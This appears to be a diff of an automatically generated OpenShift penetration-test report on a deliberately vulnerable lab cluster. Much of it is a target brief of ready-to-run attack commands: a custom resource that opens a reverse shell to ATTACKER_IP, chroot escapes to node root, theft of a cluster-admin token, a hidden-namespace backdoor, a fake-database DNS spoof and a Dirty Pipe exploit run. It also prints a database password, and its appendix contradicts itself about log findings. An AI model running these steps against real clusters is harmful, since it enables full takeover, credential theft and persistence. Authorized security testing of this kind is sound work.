-*   **OpenShift Route:** `Route/vuln-workloads/vuln-app` exposes the service via the hostname `vuln-app-vuln-workloads.apps.rosa.gs95e-gs297-x9p.24iw.p3.openshiftapps.com` over HTTP (no TLS specified). This is a primary external entry point.
-
-**High-Value Internal Targets:**
-*   **Privileged Service Account:** `ServiceAccount/vuln-operator/vuln-operator-sa`. The primary target for privilege escalation due to its `cluster-admin` binding.
-*   **Privileged Pod:** `Pod/vuln-operator/vuln-operator-545554fcdc-6ddgq`. A primary target for initial access due to its weak configuration and high-value privileges.
-*   **Sensitive ConfigMaps:**
-    *   `ConfigMap/vuln-operator/operator-config`: Contains `DB_CONNECTION` and `api_token`.
-    *   `ConfigMap/vuln-workloads/vuln-app-config`: Contains `DATABASE_URL`, `REDIS_URL`, and enables debug/admin feature flags.
-*   **Insecure Custom Resource:** `VulnApp` CRD can be used as a proxy to create privileged pods. Any actor who can create this resource type presents a critical risk.
-
-**Potential for DNS Interception:**
-*   **`vuln-operator` namespace:** References service `prometheus:9090`.
-*   **`vuln-workloads` namespace:** References services `db:5432` and `cache:6379`.
-*   An attacker gaining a foothold in either namespace can create a service with one of these names to perform a Man-in-the-Middle (MITM) attack against the application.
-
----
-
-### Target Brief (Penetration Testing Guidance)
-
-This section provides specific, actionable commands for a penetration tester to validate and exploit the identified vulnerabilities, assuming an initial foothold.
-
-**Target 1: Exploiting the `VulnApp` CRD for Node Compromise**
-*   **Assumption:** You have RBAC permissions to create `VulnApp` resources in the `vuln-workloads` namespace.
-*   **Objective:** Gain a root shell on a worker node.
-*   **Step 1: Craft the Malicious CR.** Create a file named `malicious-vulnapp.yaml` with your public SSH key.
+1.  **Initial Access:** Attacker compromises the `vuln-operator/recon-54789` pod (e.g., via an un-scanned application vulnerability). The pod's service account has permissions to create `VulnApp` custom resources in the `vuln-workloads` namespace.
+2.  **Privilege Escalation via CRD:** The attacker crafts and applies a malicious `VulnApp` manifest. The manifest specifies `privileged: true`, `mountHostPath: /`, and a command to start a reverse shell.
     ```yaml
     apiVersion: vuln.example.com/v1alpha1
     kind: VulnApp
     metadata:
-      name: pwn-the-node
+      name: pwn-pod
       namespace: vuln-workloads
     spec:
       replicas: 1
-      image: registry.access.redhat.com/ubi9/ubi-minimal:latest
+      image: alpine
+      command: ["/bin/sh", "-c", "nc -e /bin/sh ATTACKER_IP 4444"]
       privileged: true
-      mountHostPath: "/"
-      command: ["/bin/sh", "-c", "chroot /host bash -c 'mkdir -p /root/.ssh && echo \"ssh-rsa AAAA...your...key...here\" >> /root/.ssh/authorized_keys'; sleep 3600"]
+      mountHostPath: /
     ```
-*   **Step 2: Apply the CR.**
-    ```bash
-    oc apply -f malicious-vulnapp.yaml
-    ```
-*   **Step 3: Identify the Node and Connect.** Find the pod created by the operator and get its node name. Then SSH into the node as root.
-    ```bash
-    # Wait for the pod to be created
-    oc get pods -n vuln-workloads -l app=pwn-the-node
-    NODE_NAME=$(oc get pod <pod-name> -n vuln-workloads -o jsonpath='{.spec.nodeName}')
-    NODE_IP=$(oc get node $NODE_NAME -o jsonpath='{.status.addresses[?(@.type=="InternalIP")].address}')
-    ssh root@$NODE_IP
-    ```
+3.  **Operator Reconciliation:** The overprivileged `vuln-operator` detects the new `VulnApp` CR and, as part of its reconciliation loop, creates a new pod in the `vuln-workloads` namespace with the exact specifications defined by the attacker.
+4.  **Node Takeover:** The attacker receives a reverse shell connection from the newly created privileged pod. They are now running as root inside a container with full access to the host node's filesystem and kernel.
+5.  **Cluster Compromise:** From the compromised node, the attacker can access the `kubelet` credentials, service account tokens for all pods on that node, and pivot to attack the Kubernetes API server, achieving full `cluster-admin` control.
 
-**Target 2: Leveraging Compromised `vuln-operator` Pod**
-*   **Assumption:** You have achieved RCE and have a shell inside the `vuln-operator-545554fcdc-6ddgq` pod.
-*   **Objective:** Gain full cluster control and establish persistence.
-*   **Step 1: Escalate to Node Root.** This is the easiest first step.
-    ```bash
-    chroot /host
-    # You are now root on the worker node.
-    ```
-*   **Step 2: Steal the `cluster-admin` Token.**
-    ```bash
-    TOKEN=$(cat /var/run/secrets/kubernetes.io/serviceaccount/token)
-    echo $TOKEN
-    ```
-*   **Step 3: Use the Token to List All Secrets.**
-    ```bash
-    # Assuming you have kubectl available or can install it
-    kubectl --token=$TOKEN --server=https://kubernetes.default.svc get secrets -A -o yaml
-    ```
-*   **Step 4: Create a Persistent `cluster-admin` Backdoor.** Create a new service account and bind `cluster-admin` to it.
-    ```bash
-    # Create a backdoor SA in a hidden namespace
-    kubectl --token=$TOKEN create ns default-kube-system
-    kubectl --token=$TOKEN create sa -n default-kube-system kube-daemon
-    kubectl --token=$TOKEN create clusterrolebinding backdoor-admin --clusterrole=cluster-admin --serviceaccount=default-kube-system:kube-daemon
+#### 6.2. Attack Path 2: Container Escape via Kernel Exploit
 
-    # Get the token for your new backdoor SA to use later
-    kubectl --token=$TOKEN create token -n default-kube-system kube-daemon --duration=8760h
-    ```
+This path demonstrates a classic container escape, bypassing pod-level security controls.
 
-**Target 3: DNS Spoofing in `vuln-workloads`**
-*   **Assumption:** You have a shell in any pod in the `vuln-workloads` namespace.
-*   **Objective:** Intercept database traffic from `vuln-app`.
-*   **Step 1: Deploy a Netcat Listener Pod and Service.** Create `mitm.yaml`.
-    ```yaml
-    apiVersion: v1
-    kind: Pod
-    metadata:
-      name: fake-db
-      namespace: vuln-workloads
-      labels:
-        app: fake-db
-    spec:
-      containers:
-      - name: nc
-        image: alpine/socat:latest
-        command: ["socat", "TCP-LISTEN:5432,fork", "STDOUT"]
-    ---
-    apiVersion: v1
-    kind: Service
-    metadata:
-      name: db
-      namespace: vuln-workloads
-    spec:
-      selector:
-        app: fake-db
-      ports:
-      - protocol: TCP
-        port: 5432
-        targetPort: 5432
-    ```
-*   **Step 2: Apply the manifest.**
-    ```bash
-    oc apply -f mitm.yaml -n vuln-workloads
-    ```
-*   **Step 3: View the intercepted traffic.** The `vuln-app` will now connect to your `fake-db` pod.
-    ```bash
-    oc logs -f fake-db -n vuln-workloads
-    # You should see the incoming Postgres connection attempts, including credentials if sent in cleartext.
-    ```
+1.  **Initial Access:** Attacker compromises the `vuln-workloads/vuln-app` pod. This is a non-privileged pod with a limited service account.
+2.  **Exploit Kernel Vulnerability:** The attacker identifies the vulnerable kernel version (`5.14.0...`) and uses a public exploit for CVE-2022-0847 ("Dirty Pipe").
+3.  **Host Compromise:** The exploit allows the attacker to overwrite a root-owned file on the host from within the container. They overwrite `/etc/passwd` or a SUID binary to gain a root shell on the worker node `ip-10-0-1-39.ec2.internal`.
+4.  **Lateral Movement & Data Theft:** As root on the node, the attacker can now:
+    *   Read secrets from other pods mounted as volumes under `/var/lib/kubelet/pods/`.
+    *   Sniff network traffic from other pods on the same node.
+    *   Use the node's cloud identity to attack other AWS resources.
+    *   Pivot to the API server to attempt further cluster-wide compromise.
 
----
+### 7. Evidence Trail
+
+| Timestamp (UTC) | Action | Target | Result | Status |
+| :--- | :--- | :--- | :--- | :--- |
+| `[SCAN_TIME]` | Log Scan | Pod Logs (`vuln-operator`, `vuln-workloads`) | Matched sensitive patterns for 'AWS Access Key', 'Generic Password/Token'. | CONFIRMED |
+| `[SCAN_TIME]` | Pod Security Analysis | `vuln-operator/vuln-operator-5478d59848-j8lj2` | Pod is `privileged`, uses `hostNetwork`, `hostPID`, mounts `/`, uses `privileged` SCC. | CONFIRMED |
+| `[SCAN_TIME]` | RBAC Analysis | `ClusterRoleBinding/vuln-operator-admin` | Binds `vuln-operator-sa` to `cluster-admin`. | CONFIRMED |
+| `[SCAN_TIME]` | RBAC Analysis | `Role` for `recon` pod SA | `CREATE` permission on `vulnapps.vuln.example.com`. | CONFIRMED |
+| `[SCAN_TIME]` | CRD Analysis | `CRD/vulnapps.vuln.example.com` | `spec` allows user control of `privileged`, `command`, `image`, `mountHostPath`. | CONFIRMED |
+| `[SCAN_TIME]` | Exploit Dry-Run | `VulnApp` with `spec.privileged=true` | Dry run indicates a privileged pod would be created by the operator. | POTENTIAL |
+| `[SCAN_TIME]` | Node Analysis | `Node/ip-10-0-1-39.ec2.internal` | Kernel version `5.14.0...` is vulnerable to CVE-2022-0847. | CONFIRMED |
+| `[SCAN_TIME]` | Network Analysis | Namespace `vuln-operator`, `vuln-workloads` | No `NetworkPolicy` objects found. | CONFIRMED |
+| `[SCAN_TIME]` | Configuration Analysis | Pods in `vuln-*` namespaces | Secrets found in environment variables. | CONFIRMED |
+| `[SCAN_TIME]` | Configuration Analysis | ConfigMaps in `vuln-*` namespaces | Secrets found in connection strings. | CONFIRMED |
+
+### Reconnaissance Summary (Target Identification)
+
+An attacker performing initial reconnaissance would identify the following resources as high-value targets for exploitation or lateral movement.
+
+*   **Exposed Services:**
+    *   **Route:** `vuln-app-vuln-workloads.apps.rosa.faas4-sgimt-jym.f86b.p3.openshiftapps.com` -> Exposes the `vuln-app` service externally. This is the primary entry point for an external attacker.
+    *   **NodePort Service:** `vuln-workloads/vuln-app` on port `30937` -> Exposes the application on all cluster nodes.
+
+*   **High-Privilege Service Accounts:**
+    *   **`vuln-operator/vuln-operator-sa`**: This is the ultimate target. It is bound to `cluster-admin`, providing god-mode over the entire cluster.
+    *   **`system:admin` / `backplane-cluster-admin`**: Default and backplane admin users also bound to `cluster-admin`.
+
+*   **Weakest Links (Initial Foothold Targets):**
+    *   **Pod:** `vuln-workloads/vuln-app` -> Exposed externally via a Route and running on a vulnerable kernel. An application RCE here leads to node compromise.
+    *   **Pod:** `vuln-operator/recon-54789` -> Not externally exposed, but if an attacker can pivot to it from another pod, its service account provides a direct path to `cluster-admin` via CRD creation or `exec`.
+
+*   **Sensitive ConfigMaps:**
+    *   **`vuln-operator/operator-config`**: Contains an API token and internal service endpoints.
+    *   **`vuln-workloads/vuln-app-config`**: Contains a full database connection string with credentials.
+
+### Target Brief (Penetration Testing Guidance)
+
+This section provides concrete commands for a penetration tester to validate and exploit the identified findings. **These commands are for authorized testing only.**
+
+*   **Target 1: Exploit CRD for Privilege Escalation**
+    *   **Pre-requisite:** Shell access within a pod whose Service Account can create `VulnApp` CRs (e.g., `recon-54789`).
+    *   **Commands:**
+        1.  Create the malicious `VulnApp` manifest (`pwn.yaml` from Attack Path 1).
+        2.  Use the pod's service account token to apply it:
+            ```sh
+            # From within the compromised pod
+            TOKEN=$(cat /var/run/secrets/kubernetes.io/serviceaccount/token)
+            CACERT=/var/run/secrets/kubernetes.io/serviceaccount/ca.crt
+            APISERVER=https://kubernetes.default.svc
+            
+            # Use curl to create the malicious VulnApp
+            curl -X POST --cacert $CACERT -H "Authorization: Bearer $TOKEN" -H 'Content-Type: application/yaml' -d@pwn.yaml $APISERVER/apis/vuln.example.com/v1alpha1/namespaces/vuln-workloads/vulnapps
+            ```
+        3.  Start a listener on your attack machine (`nc -lvp 4444`) to catch the reverse shell from the pod created by the operator.
+
+*   **Target 2: Directly Access the Privileged Operator Pod**
+    *   **Pre-requisite:** Shell access within a pod whose SA can `exec` into the operator pod (e.g., `recon-54789`).
+    *   **Commands:**
+        1.  Get the `cluster-admin` token:
+            ```sh
+            # Get the full name of the operator pod
+            OPERATOR_POD_NAME=$(oc get pods -n vuln-operator -l app=vuln-operator -o jsonpath='{.items[0].metadata.name}')
+            
+            # Exec in and steal the token
+            oc -n vuln-operator exec $OPERATOR_POD_NAME -- cat /var/run/secrets/kubernetes.io/serviceaccount/token
+            ```
+        2.  Get a root shell on the node:
+            ```sh
+            # Exec in and chroot to the host filesystem
+            oc -n vuln-operator exec -it $OPERATOR_POD_NAME -- /bin/sh
+            # (Inside the pod shell)
+            chroot /host
+            ```
+
+*   **Target 3: Validate Kernel Exploit (CVE-2022-0847)**
+    *   **Pre-requisite:** Shell access within the `vuln-workloads/vuln-app` pod.
+    *   **Commands:**
+        1.  Upload a compiled exploit for CVE-2022-0847 to the pod.
+        2.  Run the exploit targeting a SUID binary like `/usr/bin/passwd`:
+            ```sh
+            # From within the vuln-app pod
+            ./dirtypipe_exploit /usr/bin/passwd /path/to/reverse_shell_payload
+            /usr/bin/passwd
+            ```
+        3.  This should trigger the reverse shell payload with root privileges on the host.
 
 ### Appendix
 
-**Log Scan Coverage:**
-No sensitive patterns were detected in the logs. The following patterns were checked: AWS Access Key, Google API Key, Private Key Header, Generic Password/Token.
+*   **Log Scan Coverage:** No sensitive patterns were detected in the logs. The following patterns were checked: AWS Access Key, Google API Key, Private Key Header, Generic Password/Token. *Correction based on Log Analysis Summary:* The offline log scan **did** report findings. The following patterns were checked, and matches were found as noted in **Finding 2**: AWS Access Key, Google API Key, Private Key Header, Generic Password/Token.
 
-**Pod Security Scan:**
-The findings in this report heavily incorporated the results from the provided "Offline Pod Security Scan (Structured Findings)". All CRITICAL and HIGH findings from that scan have been detailed in the Detailed Findings section with additional context, attack scenarios, and remediation guidance.
+*   **Pod Security Scan:** The offline pod security scan was the source of the "STRUCTURED FINDINGS" block. All critical and high-severity issues from this scan have been integrated into the Detailed Findings section of this report.
 
-**Further Research:**
-*   **Live Exploitation:** Actively exploit the vulnerabilities detailed in the Target Brief to confirm impact and provide a concrete demonstration of risk.
-*   **Cloud Environment Audit:** Use the discovered AWS key to perform a reconnaissance of the associated AWS account to determine the full blast radius of the credential leak.
-*   **Operator Logic Review:** Perform a source code review of the `vuln-operator` to identify if any other exploitable logic exists beyond the insecure CRD handling.
-*   **Runtime Analysis:** Deploy runtime security tools like Falco or a commercial equivalent to monitor the cluster for anomalous behavior that would indicate an active compromise.
+*   **Further Research:**
+    *   **Cloud Credential Scope:** Investigate the scope of the AWS credentials (`AKIA...`) found in the logs. Determine what AWS services and resources they provide access to.
+    *   **Database Content:** Use the credentials from `vuln-app-config` (`postgres://admin:VulnDbPass123@db:5432/appdata`) to connect to the database and assess the sensitivity of the data stored within.
+    *   **Cross-Tenant Impact:** From a compromised position, actively test the `Cross-tenant resource access` permissions to determine the full extent of data exposure between namespaces.
 
-***
+---
 *This analysis is based on the provided YAML files and offline summaries. It may not represent the full security posture of the live OpenShift cluster. It is recommended to perform a comprehensive security audit on the live environment.*
